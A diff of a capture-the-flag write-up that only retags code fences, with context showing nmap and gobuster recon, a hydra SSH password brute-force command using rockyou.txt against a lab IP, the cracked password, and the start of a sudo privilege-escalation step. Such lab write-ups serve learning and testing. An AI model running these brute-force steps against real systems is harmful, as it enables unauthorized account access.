@@ -30,7 +30,7 @@ silent-scan $TARGET
 nmap -sVC -p $TARGET -oN service
 ```
 **Output**
-```
+```text
 PORT   STATE SERVICE VERSION
 22/tcp open  ssh     OpenSSH 7.2p2 Ubuntu 4ubuntu2.8 (Ubuntu Linux; protocol 2.0)
 80/tcp open  http    Apache httpd 2.4.18 ((Ubuntu))
@@ -49,7 +49,7 @@ gobuster dir -u http://$TARGET -w /usr/share/wordlists/dirb/common.txt -x php,ht
 ```
 
 **Output**
-```
+```text
 images               (Status: 301) [Size: 317] [--> http://10.130.140.237/images/]
 index.html           (Status: 200) [Size: 5439]
 index.html           (Status: 200) [Size: 5439]
@@ -61,7 +61,7 @@ ___
 
 ### We navigate to robots.txt
 **Output**
-```
+```text
 User-agent: rockyou 
 Disallow: /
 ```
@@ -73,7 +73,7 @@ hydra -L meliodas -P /usr/share/wordlists/rockyou.txt ssh://$TARGET -t 4 -V
 ```
 
 **Output**
-```
+```text
 [22][ssh] host: 10.130.140.237   login: meliodas   password: iloveyou1
 1 of 1 target successfully completed, 1 valid password found
 Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-05-23 12:11:20
@@ -88,7 +88,7 @@ sudo -l
 ```
 
 **Output**
-```
+```bash
 meliodas@ubuntu:~$ cat bak.py 
 #!/usr/bin/env python
 import os
